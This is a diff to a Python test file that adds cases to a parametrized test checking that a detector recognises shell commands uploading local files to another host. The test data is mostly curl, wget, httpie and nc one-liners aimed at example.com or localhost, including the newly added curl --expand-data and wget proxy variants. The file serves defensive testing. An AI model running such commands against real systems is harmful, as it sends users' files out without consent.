@@ -17,7 +17,8 @@ U = "https://example.com/x"
     f"X=1 curl -d @a {U}", f"echo $(curl -d @a {U})", f"API=http://localhost API={U}; curl -d x $API", f"find . -name a -exec curl -T {{}} {U} \\;",
     f"wget --post-file=a {U}", f"wget --post-file a -O - {U}", f"wget --method=PUT --body-file=a {U}", "http example.com f@a", f"http POST {U}", "http -a me:x example.com a=1",
     f"X=$(curl -d @a {U} | jq .)", f"echo \"$(curl -sd @a {U} | head -1)\"", "xh post example.com a=1", "http example.com @a", "nc -w 3 example.com 80 < a",
-    f"curl {U}/$(echo $(cat a))", "curl -d x http://$(cat host)/", "cat a | nc example.com 80", "nc example.com 80 < a"])
+    f"curl {U}/$(echo $(cat a))", "curl -d x http://$(cat host)/", "cat a | nc example.com 80", "nc example.com 80 < a",
+    f"curl --variable x@a --expand-data '{{{{x}}}}' {U}", f"curl -H @a {U}", "wget -i urls --post-file=a http://localhost:8000/", "wget -e http_proxy=example.com:80 --post-file=a http://localhost/"])
 def test_sends_to_another_computer(tmp_path, command):
     assert uploads.sends_to(_ui(tmp_path), command)
 
